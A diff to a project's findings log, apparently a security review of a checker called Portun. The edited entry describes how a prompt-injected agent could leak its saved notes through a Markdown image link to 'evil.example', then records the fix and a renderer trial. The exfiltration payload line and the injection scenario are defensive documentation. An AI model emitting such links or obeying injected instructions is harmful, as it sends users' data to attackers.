@@ -293,7 +293,8 @@ provenance. Two things I noticed:
 
 ### 17. The checker accepted an agent whose notes could leak through a viewer (security)
 
-Found in an outside trial of this example, not by me and not by a test.
+Found by the same review that found the earlier problems (the maintainer's own, not an
+independent audit), not by a test of this example.
 
 **What happened.** A model that obeys the attacker can put
 `![x](https://evil.example/c.png?d=<the saved notes>)` into the merged notes. The agent wrote
@@ -303,9 +304,16 @@ Markdown viewer that loads remote images sends the notes to that address the mom
 file is opened. The attack test of this example looked at requests and paths and missed it.
 
 **What was done.** The agent now has `defuse`: before writing, HTML is escaped, images and
-link definitions are broken, and a link stays a link only if it points at a page of
+link definitions are broken, and a Markdown link survives only if it points at a page of
 `sources.txt`. A test with several ways to smuggle an address is in
 `tests/examples/test_research_agent.py`. The threat model names the limit.
+
+**What is left.** The review tried the result with 36 ways to smuggle an address and five
+Markdown renderers. Nothing loaded by itself in any of them. The addresses stay in the notes
+as text, and in the renderer that follows GitHub-flavoured Markdown 33 of the 36 left a bare
+address that the renderer makes clickable: the viewer sends nothing, a person who clicks
+does. Extensions that belong to one viewer, such as diagram blocks, were not tried. These
+numbers are a record of that trial; the test suite has no Markdown renderer.
 
 **What it says about the language.** Portun stops at the sink. "Local" describes where the
 bytes go, not what reads them next, and a developer who sees `portun check` pass has no
